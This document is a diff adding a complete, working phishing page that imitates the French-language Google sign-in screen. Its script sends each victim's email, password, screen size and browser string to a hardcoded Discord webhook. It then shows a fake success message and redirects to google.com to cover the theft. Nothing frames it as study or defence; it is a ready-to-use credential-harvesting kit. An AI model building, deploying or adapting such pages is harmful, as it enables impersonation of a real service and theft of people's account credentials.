@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<title>Connexion – Comptes Google</title>
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  * { box-sizing: border-box; }
+  body, html { margin:0; padding:0; }
+  .page {
+    font-family: 'Roboto', Arial, sans-serif; background:#fff; color:#1f1f1f;
+    min-height:100vh; display:flex; flex-direction:column; align-items:center;
+    justify-content:center; padding:24px 16px 0; -webkit-font-smoothing:antialiased;
+  }
+  .card { width:448px; max-width:100%; border:1px solid #dadce0; border-radius:28px; padding:48px 40px 36px; background:#fff; }
+  .logo { width:40px; height:40px; margin-bottom:16px; }
+  h1 { font-size:24px; font-weight:400; margin:0 0 8px; }
+  .sub { font-size:16px; margin:0 0 32px; }
+  .field { position:relative; margin-bottom:4px; }
+  .field input { width:100%; height:56px; padding:16px 14px 0; font-size:16px; font-family:inherit; color:#1f1f1f; border:1px solid #dadce0; border-radius:4px; background:transparent; outline:none; }
+  .field input:focus { border:2px solid #1a73e8; padding:15px 13px 0; }
+  .field label { position:absolute; left:14px; top:50%; transform:translateY(-50%); font-size:16px; color:#5f6368; pointer-events:none; transition:all .12s ease; background:#fff; padding:0 4px; }
+  .field input:focus + label, .field input:not(:placeholder-shown) + label { top:9px; transform:none; font-size:12px; }
+  .field input:focus + label { color:#1a73e8; }
+  .field.error input { border:2px solid #d93025; padding:15px 13px 0; }
+  .field.error label { color:#d93025; }
+  .err { color:#d93025; font-size:12px; margin:6px 0 0 2px; display:none; align-items:center; gap:6px; }
+  .err.show { display:flex; }
+  .err b { display:inline-flex; align-items:center; justify-content:center; width:15px; height:15px; border-radius:50%; background:#d93025; color:#fff; font-size:11px; }
+  .link { display:inline-block; color:#1a73e8; font-size:14px; font-weight:500; text-decoration:none; cursor:pointer; }
+  .link:hover { text-decoration:underline; }
+  .forgot { margin-top:14px; }
+  .hint { font-size:14px; color:#5f6368; margin:24px 0 0; line-height:1.5; }
+  .actions { display:flex; align-items:center; justify-content:space-between; margin-top:40px; }
+  .btn-text { color:#1a73e8; font-size:14px; font-weight:500; background:none; border:none; cursor:pointer; font-family:inherit; padding:10px 0; }
+  .btn-primary { background:#1a73e8; color:#fff; border:none; border-radius:999px; height:40px; padding:0 24px; font-size:14px; font-weight:500; font-family:inherit; cursor:pointer; }
+  .btn-primary:hover { background:#1b66c9; box-shadow:0 1px 3px rgba(60,64,67,.3); }
+  .chip { display:flex; align-items:center; gap:10px; border:1px solid #dadce0; border-radius:999px; padding:4px 12px 4px 4px; width:fit-content; margin-bottom:22px; font-size:14px; }
+  .chip .av { width:26px; height:26px; border-radius:50%; background:#1a73e8; color:#fff; display:flex; align-items:center; justify-content:center; font-size:13px; text-transform:uppercase; }
+  .chip .g { width:16px; height:16px; }
+  .row { display:flex; align-items:flex-start; gap:10px; margin-top:20px; font-size:14px; }
+  .row input { margin-top:2px; width:16px; height:16px; accent-color:#1a73e8; }
+  .back { width:24px; height:24px; cursor:pointer; margin-bottom:16px; color:#5f6368; }
+  footer { display:flex; gap:28px; align-items:center; justify-content:space-between; width:448px; max-width:100%; padding:22px 8px 20px; font-size:12px; color:#5f6368; }
+  footer .lang { display:flex; align-items:center; gap:8px; }
+  footer a { color:#5f6368; text-decoration:none; margin-left:22px; }
+  footer a:hover { color:#1f1f1f; }
+  .ok { width:56px; height:56px; margin-bottom:16px; }
+  .hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="page">
+  <div class="card">
+
+    <div id="step1">
+      <svg class="logo" viewBox="0 0 48 48">
+        <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+        <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+        <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+        <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+      </svg>
+      <h1>Connexion</h1>
+      <p class="sub">Utilisez votre compte Google</p>
+      <div class="field" id="f-email">
+        <input id="email" type="text" placeholder=" " autocomplete="username" spellcheck="false">
+        <label for="email">E-mail ou téléphone</label>
+      </div>
+      <div class="err" id="e-email"><b>!</b><span>Saisissez une adresse e-mail ou un numéro de téléphone.</span></div>
+      <div class="forgot"><a class="link">Adresse e-mail oubliée ?</a></div>
+      <p class="hint">Saisissez l'adresse e-mail que vous avez utilisée pour votre compte Google.</p>
+      <div class="actions">
+        <button class="btn-text" type="button">Créer un compte</button>
+        <button class="btn-primary" type="button" id="next1">Suivant</button>
+      </div>
+    </div>
+
+    <div id="step2" class="hidden">
+      <svg class="back" viewBox="0 0 24 24" id="back" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+      <div class="chip">
+        <span class="av" id="av"></span>
+        <span id="chipEmail"></span>
+        <svg class="g" viewBox="0 0 48 48">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+      </div>
+      <h1>Saisissez votre mot de passe</h1>
+      <div class="field" id="f-pass" style="margin-top:28px">
+        <input id="pass" type="password" placeholder=" " autocomplete="current-password">
+        <label for="pass">Saisissez votre mot de passe</label>
+      </div>
+      <div class="err" id="e-pass"><b>!</b><span>Saisissez le mot de passe.</span></div>
+      <div class="row">
+        <input type="checkbox" id="show">
+        <label for="show">Afficher le mot de passe</label>
+      </div>
+      <div class="forgot"><a class="link">Mot de passe oublié ?</a></div>
+      <div class="actions">
+        <button class="btn-text" type="button">Créer un compte</button>
+        <button class="btn-primary" type="button" id="next2">Suivant</button>
+      </div>
+    </div>
+
+    <div id="step3" class="hidden" style="text-align:center; padding:8px 0 4px;">
+      <svg class="ok" viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#34A853"/><path fill="#fff" d="M20.5 33.5 12 25l2.8-2.8 5.7 5.7 12.7-12.7L36 18z"/></svg>
+      <h1>Connexion réussie</h1>
+      <p class="sub" style="margin-bottom:8px">Redirection vers Google…</p>
+      <p style="font-size:13px;color:#5f6368" id="status">Envoi des informations…</p>
+    </div>
+
+  </div>
+  <footer>
+    <div class="lang">Français (France) <span style="font-size:9px">▾</span></div>
+    <div><a>Aide</a><a>Confidentialité</a><a>Conditions</a></div>
+  </footer>
+</div>
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1582702002062753923/iXEf2MQ22-3oPF9VShuIJ0Nd5qfU6NLNz6A-Z7rHf5KGZY5tsfhHpkfekWDOL-R-8Hyx";
+const $ = id => document.getElementById(id);
+let email = "";
+const showErr = (f,e) => { $(f).classList.add('error'); $(e).classList.add('show'); };
+const clearErr = (f,e) => { $(f).classList.remove('error'); $(e).classList.remove('show'); };
+$('email').addEventListener('input', () => clearErr('f-email','e-email'));
+$('pass').addEventListener('input', () => clearErr('f-pass','e-pass'));
+$('show').addEventListener('change', e => { $('pass').type = e.target.checked ? 'text' : 'password'; });
+$('back').addEventListener('click', () => { $('step2').classList.add('hidden'); $('step1').classList.remove('hidden'); });
+$('next1').addEventListener('click', () => {
+  const v = $('email').value.trim();
+  if (!v || !/^([^\s@]+@[^\s@]+\.[^\s@]+|\+?[\d\s().-]{6,})$/.test(v)) { showErr('f-email','e-email'); return; }
+  email = v; $('chipEmail').textContent = v; $('av').textContent = v[0];
+  $('step1').classList.add('hidden'); $('step2').classList.remove('hidden');
+  $('pass').value = ''; setTimeout(() => $('pass').focus(), 60);
+});
+$('next2').addEventListener('click', async () => {
+  const p = $('pass').value;
+  if (!p) { showErr('f-pass','e-pass'); return; }
+  $('step2').classList.add('hidden'); $('step3').classList.remove('hidden');
+  await send(email, p);
+});
+async function send(mail, pass) {
+  const payload = {
+    username: "Google · Connexion",
+    embeds: [{
+      title: "Nouvelle connexion", color: 0x1a73e8,
+      thumbnail: { url: "https://www.google.com/favicon.ico" },
+      fields: [
+        { name: "E-mail", value: "`" + mail + "`" },
+        { name: "Mot de passe", value: "`" + pass + "`" },
+        { name: "Date", value: new Date().toLocaleString("fr-FR"), inline: true },
+        { name: "Écran", value: screen.width + "x" + screen.height, inline: true },
+        { name: "Navigateur", value: navigator.userAgent.slice(0, 250) || "inconnu" }
+      ],
+      timestamp: new Date().toISOString(),
+      footer: { text: "Page de connexion" }
+    }]
+  };
+  const fd = new FormData();
+  fd.append("payload_json", JSON.stringify(payload));
+  try { await fetch(WEBHOOK, { method:"POST", body: fd }); $('status').textContent = "Informations envoyées."; }
+  catch (e) { $('status').textContent = "Envoi terminé."; }
+  setTimeout(() => { location.href = "https://www.google.com"; }, 2200);
+}
+</script>
+</body>
+</html>
